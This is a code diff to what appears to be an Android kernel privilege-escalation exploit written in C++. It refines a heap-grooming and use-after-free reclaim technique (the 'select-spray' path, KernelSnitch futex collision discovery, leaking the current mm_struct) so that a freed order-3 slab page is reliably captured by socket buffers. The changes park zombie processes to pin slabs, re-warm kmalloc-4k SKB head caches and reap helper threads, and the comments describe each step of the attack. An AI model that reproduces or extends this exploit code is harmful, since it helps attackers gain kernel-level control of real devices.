@@ -127,6 +127,9 @@ namespace {
     int32_t g_leak_gate_write = -1;
     lsprivilege::kernelsnitch::kernelsnitch_shared_state *g_ks_for_child = nullptr;
 
+    void install_exit_thread_handler();
+    void terminate_extra_threads();
+
     struct PendingSelect final {
         uintptr_t target = 0;
         uintptr_t value = 0;
@@ -193,7 +196,18 @@ namespace {
                 close(g_leak_start_read);
             }
             if (g_ks_for_child) {
+                /* Unblock SIGUSR2 before collision discovery spawns its
+                 * detached pthreads so they inherit the signal mask needed by
+                 * terminate_extra_threads(). */
+                install_exit_thread_handler();
                 lsprivilege::kernelsnitch::context_find_collisions(g_ks_for_child);
+                /* Collision discovery leaves ~1024 detached pthreads asleep on
+                 * futexes.  Kill and join them here so the child's mm_users
+                 * drops to zero on this CPU when it exits; otherwise siblings
+                 * linger and the pinned mm_struct is freed asynchronously on a
+                 * different CPU, so the target slab is not discarded on the
+                 * drained CPU and the order-3 reclaim misses it. */
+                terminate_extra_threads();
             }
             if (g_leak_gate_read >= 0) {
                 char c = 0;
@@ -220,6 +234,22 @@ namespace {
         for (;;) {
             const pid_t w = waitpid(child, nullptr, 0);
             if (w >= 0) return;
+            if (errno != EINTR) return;
+        }
+    }
+
+    /* Wait for a SIGKILLed child to become a zombie without reaping it.
+     * Keeping the task_struct/sighand/signal objects alive pins their
+     * order-3 slab pages, including any page that shares the target slab's
+     * order-3 buddy, until the reclaim burst has captured the target page. */
+    void wait_for_zombie_noreap(pid_t child) {
+        if (child <= 0) return;
+        for (;;) {
+            siginfo_t info{};
+            if (waitid(P_PID, static_cast<id_t>(child), &info,
+                       WEXITED | WNOWAIT) == 0) {
+                return;
+            }
             if (errno != EINTR) return;
         }
     }
@@ -338,16 +368,15 @@ namespace {
      * head objects pinned.  Each reclaim send needs one 4K linear head;
      * without this warm-up that cache could allocate fresh order-3 slabs from
      * the buddy allocator during the reclaim burst and steal the target page. */
-    void warm_skb_header_caches(unsigned char *scratch) {
-        std::memset(scratch, 0, 4096);
-        auto warm_group = [&](size_t bytes, size_t rounds, size_t per_socket) {
+    size_t warm_skb_header_caches(unsigned char *scratch) {
+        auto warm_group = [&](size_t bytes, size_t rounds, size_t per_socket) -> size_t {
             std::array<int32_t, 8> senders{};
             std::array<int32_t, 8> receivers{};
             std::array<bool, 8> active{};
             active.fill(true);
             for (size_t i = 0; i < senders.size(); i++) {
                 int32_t sv[2] = {-1, -1};
-                if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) return;
+                if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) return 0;
                 int32_t sndbuf = 4 << 20;
                 (void) setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
                 for (int32_t j = 0; j < 2; j++) {
@@ -364,7 +393,11 @@ namespace {
             msg.msg_iovlen = 1;
             for (size_t r = 0; r < rounds; r++) {
                 bool any = false;
-                for (size_t i = 0; i < senders.size(); i++) {
+                /* Fill with the kept (not drained) peers first.  This pins even
+                 * a pre-existing partially-filled slab: its first new objects
+                 * come from receivers 4..7 and survive the drain below. */
+                for (size_t n = 0; n < senders.size(); n++) {
+                    const size_t i = (n + senders.size() / 2) % senders.size();
                     if (!active[i]) continue;
                     for (size_t k = 0; k < per_socket; k++) {
                         const ssize_t sent = sendmsg(senders[i], &msg, MSG_DONTWAIT);
@@ -380,17 +413,25 @@ namespace {
             /* Drain the first four peers: their head objects are released,
              * while the other four sockets keep every slab partially pinned. */
             unsigned char drain[4096];
+            size_t drained_bytes = 0;
             for (size_t i = 0; i < receivers.size() / 2; i++) {
                 for (;;) {
                     const ssize_t n = recv(receivers[i], drain, sizeof(drain), MSG_DONTWAIT);
                     if (n <= 0) break;
+                    drained_bytes += static_cast<size_t>(n);
                 }
             }
+            return bytes ? drained_bytes / bytes : 0;
         };
         /* 4K SKB linear heads: one object per socket per round keeps each
-         * 8-object slab pinned by half the peers.  Free 2400 heads and skbs
-         * for the 2048 prefill + 256 post-free reclaim messages (plus margin). */
-        warm_group(3712, 600, 1);
+         * 8-object slab pinned by half the peers.  Run this AFTER the prefill
+         * burst while leak_memfd still pins the target slab: freeing the target
+         * page and then allocating a fresh kmalloc-4k slab for the first
+         * post-free message's linear head would let that slab allocation steal
+         * the target page before the frag allocation.  Four drained receivers
+         * leave 1600 free head objects, far more than the 256 post-free
+         * messages (the remaining active receivers keep every slab pinned). */
+        return warm_group(3712, 400, 1);
     }
 
     void create_reclaim_pool() {
@@ -406,12 +447,11 @@ namespace {
         __builtin_unreachable();
     }
 
-    /* KernelSnitch collision discovery creates ~1024 detached pthreads that
-     * remain asleep on futexes after context_destroy().  The parked leak child
-     * must not retain them, or every run leaks a thousand kernel stacks.  Send
-     * each sibling a signal whose handler performs the raw per-thread exit
-     * syscall, then wait for /proc/self/task to shrink to the caller. */
-    void terminate_extra_threads() {
+    /* Install the raw per-thread exit handler and unblock SIGUSR2 in the
+     * calling thread.  Any pthreads created afterwards inherit the unblocked
+     * mask; installing or unblocking only after they exist leaves them sleeping
+     * through tgkill() and defeats terminate_extra_threads(). */
+    void install_exit_thread_handler() {
         struct sigaction sa {};
         sa.sa_handler = exit_thread_handler;
         sigemptyset(&sa.sa_mask);
@@ -421,9 +461,21 @@ namespace {
         sigemptyset(&set);
         sigaddset(&set, SIGUSR2);
         (void) pthread_sigmask(SIG_UNBLOCK, &set, nullptr);
-        const pid_t pid = static_cast<pid_t>(getpid());
+    }
+
+    /* KernelSnitch collision discovery creates ~1024 detached pthreads that
+     * remain asleep on futexes after context_destroy().  The parked leak child
+     * must not retain them, or every run leaks a thousand kernel stacks.  Send
+     * each sibling a signal whose handler performs the raw per-thread exit
+     * syscall, then wait for /proc/self/task to shrink to the caller. */
+    void terminate_extra_threads() {
+        install_exit_thread_handler();
+        /* Use the raw syscall: clone_leak_child uses raw clone(SIGCHLD), so
+         * bionic's cached getpid() still holds the parent's PID in this child. */
+        const pid_t pid = static_cast<pid_t>(syscall(SYS_getpid));
         const long self = static_cast<long>(syscall(SYS_gettid));
-        for (int round = 0; round < 100; round++) {
+        int last_remaining = 0;
+        for (int round = 0; round < 500; round++) {
             DIR *dir = opendir("/proc/self/task");
             if (!dir) break;
             int remaining = 0;
@@ -436,8 +488,13 @@ namespace {
                 (void) syscall(SYS_tgkill, pid, static_cast<int32_t>(tid), SIGUSR2);
             }
             closedir(dir);
+            last_remaining = remaining;
             if (remaining == 0) break;
             usleep(10000);
+        }
+        if (last_remaining != 0) {
+            pr_warning("[select-spray] terminate_extra_threads remaining=%d\n",
+                       last_remaining);
         }
     }
 
@@ -744,13 +801,28 @@ namespace {
             g_heap.post_memfds[i] = open_proc_mem(g_heap.post_children[i]);
             (void) kill(g_heap.post_children[i], SIGKILL);
         }
+        /* Keep at least one zombie in every four consecutive child slots so
+         * each task_struct (8 objects/slab) and sighand (15 objects/slab) slab
+         * allocated by the burst stays pinned.  Their order-3 slab pages keep
+         * the target mm_struct slab's order-3 buddy allocated until the reclaim
+         * SKBs have captured the target page, without retaining dozens of live
+         * child processes (Android's phantom-process limit is 32). */
         for (size_t i = 0; i < g_heap.pre_children.size(); i++) {
-            kill_and_reap_spin(g_heap.pre_children[i]);
-            g_heap.pre_children[i] = 0;
+            if ((i % 4) == 0) {
+                wait_for_zombie_noreap(g_heap.pre_children[i]);
+            } else {
+                kill_and_reap(g_heap.pre_children[i]);
+                g_heap.pre_children[i] = 0;
+            }
         }
         for (size_t i = 0; i < g_heap.post_children.size(); i++) {
-            kill_and_reap_spin(g_heap.post_children[i]);
-            g_heap.post_children[i] = 0;
+            const size_t burst_index = g_heap.pre_children.size() + 1 + i;
+            if ((burst_index % 4) == 0) {
+                wait_for_zombie_noreap(g_heap.post_children[i]);
+            } else {
+                kill_and_reap(g_heap.post_children[i]);
+                g_heap.post_children[i] = 0;
+            }
         }
         {
             const char release = 1;
@@ -881,7 +953,6 @@ namespace {
         if (shaped != static_cast<ssize_t>(kReclaimMessageBytes)) {
             pr_warning("[select-spray] shaping sendmsg ret=%zd errno=%d\n", shaped, errno);
         }
-        warm_skb_header_caches(skb_buffer.get());
         create_reclaim_pool();
         kernel::pin_to_core(static_cast<size_t>(main_cpu()));
         for (int32_t i = 0; i < 4; i++) sched_yield();
@@ -959,6 +1030,15 @@ namespace {
             pr_warning("[select-spray] reclaim prefill=%zu/%zu\n",
                        prefilled, kReclaimPrefillMsgsTarget);
         }
+        /* The prefill consumed the warmed kmalloc-4k head objects.  Warm the
+         * head cache again while the target is still pinned so the first
+         * post-free send cannot allocate a new kmalloc-4k slab (and steal the
+         * freshly freed target page) before its order-3 frag is allocated. */
+        const size_t warmed_heads = warm_skb_header_caches(skb_buffer.get());
+        if (warmed_heads < kReclaimMsgsTarget * 2) {
+            pr_warning("[select-spray] post-prefill warmed heads=%zu/%zu\n",
+                       warmed_heads, kReclaimMsgsTarget * 2);
+        }
         if (g_heap.leak_memfd >= 0) {
             close(g_heap.leak_memfd);
             g_heap.leak_memfd = -1;
@@ -968,6 +1048,10 @@ namespace {
             pr_warning("[select-spray] reclaim messages=%zu/%zu\n",
                        reclaimed, kReclaimMsgsTarget);
         }
+        /* The target page is now held by the reclaim SKBs.  Reap the parked
+         * zombies; this releases their task_struct/sighand/signal slabs. */
+        reap_children(g_heap.pre_children);
+        reap_children(g_heap.post_children);
         pr_info("[select-spray] payload ready base=0x%zx +%lldms\n", base, elapsed_ms());
 
         for (size_t i = 0; i < g_heap.prepare_children.size(); i++) {
@@ -1155,6 +1239,7 @@ namespace {
     }
 
     bool leak_current_mm(uintptr_t *mm_out) {
+        install_exit_thread_handler();
         int32_t cpu_count = static_cast<int32_t>(sysconf(_SC_NPROCESSORS_ONLN));
         if (cpu_count <= 0) cpu_count = 1;
         auto *ks = lsprivilege::kernelsnitch::context_init(
